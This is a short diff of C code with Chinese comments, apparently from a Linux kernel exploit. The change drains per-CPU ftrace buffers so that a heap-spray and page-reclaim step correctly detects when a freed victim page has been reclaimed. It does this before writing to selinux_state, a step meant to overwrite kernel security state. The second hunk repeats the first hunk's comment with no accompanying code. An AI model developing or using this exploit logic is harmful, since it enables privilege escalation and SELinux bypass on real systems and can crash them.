@@ -1486,6 +1486,27 @@ static void run_plant(unsigned long long target, int tag, int mode,
         }
     }
 
+    /*
+     * 在等目标变成僵尸**之前**把 ftrace 读空。
+     *
+     * 每个 CPU 的 ring buffer 是持续累积的，phase 1 喷淋（数千次 socket
+     * 分配）的记录都还在里面。不排空的话，后面第一轮 read 就会把这些旧
+     * 记录读出来，而 scan_page_alloc_ours() 只判断「这个 pfn 有没有被某个
+     * spray 线程分配过」，分不清 phase 1 还是 phase 2 —— 于是立刻 hit=1
+     * 退出，看起来像 10ms 就命中。实测后果是 free_seen=0 却 hit=1，代码
+     * 当成「页已回收到手」去写 selinux_state，落点其实是别人的页，
+     * PANIC_ON_OOPS=y 上直接 panic。
+     *
+     * 位置必须在 wait_zombie 之前：目标被 SIGKILL 后页释放可能马上发生，
+     * 排空放在之后会把那条 page_free 记录一起丢掉，free_seen 就永远是 0。
+     */
+    for (int cpu = 0; cpu < 8; cpu++)
+    {
+        /* read_fd 自己读到 r <= 0 才返回，且 fd 是 O_NONBLOCK，
+         * 所以一次调用就足以把当前积压读空。 */
+        (void)read_fd(g_rawfd[cpu], raw, 32u << 20);
+    }
+
     siginfo_t si;
     if (wait_zombie(T, &si))
     {
@@ -1522,6 +1543,20 @@ static void run_plant(unsigned long long target, int tag, int mode,
         g_held++;
         return;
     }
+    /*
+     * 启动 phase 2 之前先把 ftrace 缓冲区读空。
+     *
+     * 每个 CPU 的 ring buffer 是持续累积的，phase 1 喷淋（数千次 socket
+     * 分配）的记录都还在里面。不排空的话，下面第一轮 read 就会把这些**旧**
+     * 记录读出来，而 scan_page_alloc_ours() 只判断「这个 pfn 有没有被某个
+     * spray 线程分配过」，分不清是 phase 1 还是 phase 2 —— 于是立刻
+     * hit=1 退出，看起来像 10ms 就命中。
+     *
+     * 实测后果：free_seen=0 却 hit=1，代码当成「页已回收到手」，接着去写
+     * selinux_state，落点其实是别人的页，PANIC_ON_OOPS=y 上直接 panic。
+     *
+     * 排空只丢弃历史记录，不影响 phase 2 之后新产生的事件。
+     */
     atomic_store(&g_burst, 1);
     /*
      * Phase 1 is already spraying.  When the victim page is freed, release
